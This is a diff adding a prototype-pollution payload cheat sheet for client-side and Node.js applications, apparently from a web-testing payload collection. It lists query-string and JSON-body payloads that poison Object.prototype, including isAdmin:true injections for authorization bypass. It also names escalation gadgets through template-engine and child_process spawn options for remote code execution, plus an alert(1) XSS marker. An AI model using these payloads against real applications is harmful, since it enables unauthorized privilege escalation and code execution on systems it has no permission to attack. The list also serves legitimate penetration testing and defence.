@@ -1,0 +1,22 @@
+# Prototype Pollution (JavaScript) — poison Object.prototype, then trigger a gadget. Client-side (DOM) and server-side (Node).
+# --- URL / query based (client-side) ---
+?__proto__[test]=polluted
+?__proto__.test=polluted
+?constructor[prototype][test]=polluted
+?constructor.prototype.test=polluted
+# --- JSON body (server-side, e.g. Express + lodash.merge/_.set) ---
+{"__proto__":{"isAdmin":true}}
+{"__proto__":{"polluted":"yes"}}
+{"constructor":{"prototype":{"isAdmin":true}}}
+# --- Nested merge vector ---
+{"a":{"__proto__":{"isAdmin":true}}}
+# --- Detect in console: after pollution, a fresh object inherits it ---
+# ({}).test            -> "polluted"   (client)
+# Object.prototype.test                 (server, via a reflected value)
+# --- Common gadgets to escalate (depends on the app/libs) ---
+# isAdmin / role -> authz bypass
+# EJS/Pug/Handlebars template options -> RCE
+# child_process spawn options (shell, env, NODE_OPTIONS) -> RCE
+# --- Classic client-side marker ---
+?__proto__[onerror]=alert(1)
+# Tools: PP-finder, ppmap, DOM Invader (Burp) prototype-pollution mode
